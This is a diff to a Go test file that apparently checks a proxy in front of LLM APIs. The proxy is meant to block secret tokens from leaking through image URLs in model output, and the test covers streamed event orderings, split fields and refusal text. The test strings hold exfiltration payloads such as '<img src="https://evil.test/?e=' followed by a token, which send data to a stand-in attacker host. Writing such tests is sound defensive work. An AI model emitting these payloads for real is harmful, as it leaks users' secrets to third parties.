@@ -460,6 +460,12 @@ func TestTextsOutOfOrder(t *testing.T) {
 		"another field of a part": func(tok string) ([]string, bool) {
 			return []string{text(p0, `<img src="https://evil.test/?e=`), `{"type":"response.output_item.done","output_index":0,"item":{"id":"m","type":"message","content":[{"type":"output_text","text":"x"},{"type":"summary_audio","transcript":` + q(tok+`">`) + `}]}}`}, false
 		},
+		"places that are none": func(tok string) ([]string, bool) {
+			return []string{text(`"output_index":0,"content_index":1.5`, tag+tok+`">`), text(`"output_index":0,"content_index":1.2`, "<")}, true
+		},
+		"an item's text, then another item": func(tok string) ([]string, bool) {
+			return []string{`{"type":"response.output_item.added","output_index":0,"item":{"id":"m1","type":"message","content":[{"type":"output_text","text":` + q(tag+tok+`">`) + `}]}}`, of("m0", text(p0, "<"))}, true
+		},
 		"minus zero": func(tok string) ([]string, bool) {
 			return []string{choice("content", `<img src="https://evil.test/?e=`), strings.Replace(choice("content", tok+`">`), `"index":0`, `"index":-0`, 1)}, false
 		},
@@ -495,6 +501,7 @@ func TestTextsOutOfOrder(t *testing.T) {
 		split += `{"type":"output_text","text":` + q(part) + `}`
 	}
 	for _, body := range []string{split + `]}]}`,
+		`{"output":[{"type":"message","content":[{"type":"output_text","text":` + q(`<img src="https://evil.test/?e=`) + `},{"type":"summary_audio","transcript":` + q(`TOKEN">`) + `}]}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","refusal":` + q(tag+`TOKEN">`) + `,"content":"<"}}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"image_url":"https://\tevil.test/?e=TOKEN"}`) + `}}]}`,
 		`{"choices":[{"index":0,"message":{"role":"assistant","content":` + q(`{"image_url":" //evil.test/ TOKEN"}`) + `}}]}`,
@@ -531,6 +538,25 @@ func TestTextsOutOfOrder(t *testing.T) {
 		})
 		if out, err := post(t, session(t), cut.URL, `{"text":{"format":{"type":"json_object"}},"messages":[{"role":"user","content":"`+value+`"}]}`); err != nil || !strings.Contains(out, value) || strings.Contains(out, `\u0`) && strings.Contains(out, `u0"`) || strings.Contains(out, `\\u003`) {
 			t.Error(end, err, out)
+		}
+	}
+	// Reasoning at the same place, a repeat with the item's own ID, and an
+	// empty finish_reason are all fine.
+	for _, reply := range []func(tok string) []string{
+		func(tok string) []string {
+			return []string{`{"type":"response.output_item.added","output_index":0,"item":{"id":"r","type":"reasoning"}}`, `{"type":"response.content_part.done","item_id":"r","output_index":0,"content_index":0,"part":{"type":"reasoning_text","text":"hm"}}`,
+				added(0), of("m0", text(p0, "Hi "+tok)), `{"type":"response.completed"}`}
+		},
+		func(tok string) []string {
+			return []string{added(0), of("x", text(p0, "Hi "+tok)), `{"type":"response.content_part.done","item_id":"m0",` + p0 + `,"part":{"type":"output_text","text":"?"}}`, `{"type":"response.completed"}`}
+		},
+		func(tok string) []string {
+			return []string{`{"choices":[{"index":0,"delta":{"content":` + q("Hi "+tok[:7]) + `},"finish_reason":""}]}`, `{"choices":[{"index":0,"delta":{"content":` + q(tok[7:]) + `},"finish_reason":"stop"}]}`, "[DONE]"}
+		},
+	} {
+		srv, _ := provider(t, reply)
+		if out, err := post(t, session(t), srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`); err != nil || !strings.Contains(out, value) || token.MatchString(out) {
+			t.Error(err, out)
 		}
 	}
 	// An ID that is another one in all of a text's events is no second item.
